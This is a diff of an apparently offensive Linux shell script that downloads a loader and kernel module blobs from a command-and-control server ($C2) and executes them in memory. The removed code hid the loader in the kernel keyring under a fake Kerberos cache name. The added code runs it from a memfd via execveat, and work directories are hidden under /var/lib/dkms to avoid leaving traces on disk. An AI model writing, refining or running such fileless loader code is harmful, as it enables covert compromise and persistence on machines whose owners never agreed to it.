@@ -85,66 +85,54 @@ echo "[*] strategy: $STRAT"
 mkdir -p /var/lib/dkms 2>/dev/null || true
 WORK=$(mktemp -d /var/lib/dkms/.dmXXXXXX 2>/dev/null) || \
     WORK=$(mktemp -d /tmp/.dmXXXXXX) || fail "cannot create work dir"
-LOADER="$WORK/.ld"
 cleanup() { rm -rf "$WORK"; }
 trap cleanup EXIT
 
-# ---------- 2. fetch loader → keyring staging (R6/4.3) ----------
-# The loader never touches the filesystem: fetch via HTTP into a shell
-# variable, stage into the kernel keyring (add_key user), then exec it
-# via a tiny inline C that keyctl_read + manual PT_LOAD execs (Dntry
-# technique). The loader binary is absent from disk entirely.
+# ---------- 2. fetch loader into memory ----------
+# Keep the loader binary off disk and out of argv: base64 is held in a
+# shell variable, decoded on stdin, written to memfd, and executed with
+# execveat while the module blob is attached as stdin.
 LOADER_BIN=$(req GET /loader.bin | base64 -w0) || fail "loader fetch failed"
 [ -n "$LOADER_BIN" ] || fail "loader fetch failed"
-KKEY=$(printf '%s' "$LOADER_BIN" | python3 -c '
-import base64, sys
-data = base64.b64decode(sys.stdin.read())
-key = __import__("ctypes").CDLL("libc.so.6")
-# add_key syscall 248: type, desc, payload, plen, keyring
-KEY_SPEC_SESSION_KEYRING = -3
-ret = key.syscall(248, b"user", b"_krb5cc_cache", data, len(data), KEY_SPEC_SESSION_KEYRING)
-print(ret)
-')
-[ "$KKEY" -gt 0 ] 2>/dev/null || fail "keyring staging failed (key=$KKEY)"
-echo "[*] loader staged in keyring (serial $KKEY)"
+echo "[*] loader staged in memory"
 
-# exec from keyring: tiny inline reader (keyctl_read + memfd + execveat)
-# — this keeps the zero-fs property while avoiding a manual PT_LOAD
-# walker in shell (too fragile). memfd here is only used as the exec
-# vehicle for the keyring payload; the loader itself then runs from
-# anonymous memory with no path on disk.
-cat > "$WORK/.kr" <<'KREOF'
-#!/usr/bin/env python3
-import ctypes, os, sys
-KEYCTL_READ = 11
-key_serial = int(sys.argv[1])
+run_loader() { # $1 = blob file path
+    printf '%s' "$LOADER_BIN" | python3 -c '
+import base64, ctypes, os, sys
+blob_path = sys.argv[1]
+data = base64.b64decode(sys.stdin.read())
+if not data:
+    sys.exit(2)
 libc = ctypes.CDLL("libc.so.6", use_errno=True)
-# size probe
-n = libc.syscall(250, KEYCTL_READ, key_serial, 0, 0)
-if n <= 0:
-    sys.exit(1)
-buf = ctypes.create_string_buffer(n)
-r = libc.syscall(250, KEYCTL_READ, key_serial, ctypes.byref(buf), n)
-if r != n:
-    sys.exit(1)
-# memfd + execveat
-MFD = libc.syscall(319, b"kd", 0)
-os.write(MFD, buf.raw[:n])
-os.lseek(MFD, 0, 0)
-# execveat syscall 322: fd, path, argv, envp, flags (AT_EMPTY_PATH=4096)
-argv = (ctypes.c_char_p * 2)(b"kd", None)
-envp = (ctypes.c_char_p * 1)(None)
-ctypes.CDLL("libc.so.6").syscall(322, MFD, b"", argv, envp, 4096)
-KREOF
-chmod 700 "$WORK/.kr"
-LOADER_EXEC="python3 $WORK/.kr $KKEY"
+mfd = libc.syscall(319, b"ld", 0)
+if mfd < 0:
+    sys.stderr.write("memfd_create: %s\n" % os.strerror(ctypes.get_errno()))
+    sys.exit(3)
+view = memoryview(data)
+while view:
+    n = os.write(mfd, view)
+    view = view[n:]
+os.lseek(mfd, 0, 0)
+blob = os.open(blob_path, os.O_RDONLY)
+os.dup2(blob, 0)
+if blob != 0:
+    os.close(blob)
+argv = (ctypes.c_char_p * 2)(b"ld", None)
+envp = (ctypes.c_char_p * (len(os.environ) + 1))(
+    *[os.fsencode(f"{k}={v}") for k, v in os.environ.items()], None)
+ret = libc.syscall(322, mfd, b"", argv, envp, 4096)
+if ret < 0:
+    sys.stderr.write("execveat: %s\n" % os.strerror(ctypes.get_errno()))
+os.execve(f"/proc/self/fd/{mfd}", ["ld"], os.environ)
+' "$1"
+}
 
 # ---------- 2a. cached blob ----------
 if [ "$STRAT" = "cached-blob" ]; then
     echo "[*] cache hit: fetching blob"
     req GET "/blob/$KVER" > "$WORK/blob.bin" || fail "blob fetch failed"
     [ -s "$WORK/blob.bin" ] || fail "blob fetch failed"
-    $LOADER_EXEC < "$WORK/blob.bin" && echo "[+] loaded (cached)" \
+    run_loader "$WORK/blob.bin" && echo "[+] loaded (cached)" \
         || fail "loader failed"
      rm -f "$WORK/blob.bin"
 
@@ -195,8 +183,11 @@ for c in b.get("checks") or []:
          | curl -fsS -k -X POST "$C2/cache/$KVER" -H "X-Token: $TOKEN" \
              -H "Content-Type: application/octet-stream" --data-binary @- >/dev/null \
          || fail "module cache upload failed"
-     req GET "/blob/$KVER" | $LOADER_EXEC || fail "loader failed"
-     echo "[+] loaded (CI-gated compile-service)"
+     req GET "/blob/$KVER" > "$WORK/blob.bin" || fail "blob fetch failed"
+     [ -s "$WORK/blob.bin" ] || fail "blob fetch failed"
+     run_loader "$WORK/blob.bin" && echo "[+] loaded (CI-gated compile-service)" \
+         || fail "loader failed"
+     rm -f "$WORK/blob.bin"
 
  # ---------- 2c. legacy build on target ----------
  else
@@ -219,7 +210,7 @@ for c in b.get("checks") or []:
     echo "[*] fetching chacha blob back from server"
     req GET "/blob/$KVER" > "$WORK/blob.bin" || fail "blob re-fetch failed"
     [ -s "$WORK/blob.bin" ] || fail "blob re-fetch failed"
-    $LOADER_EXEC < "$WORK/blob.bin" && echo "[+] loaded (fresh build)" \
+    run_loader "$WORK/blob.bin" && echo "[+] loaded (fresh build)" \
         || fail "loader failed"
     rm -rf "$SRC_DIR" "$WORK/blob.bin" "$WORK/build.log"
 fi
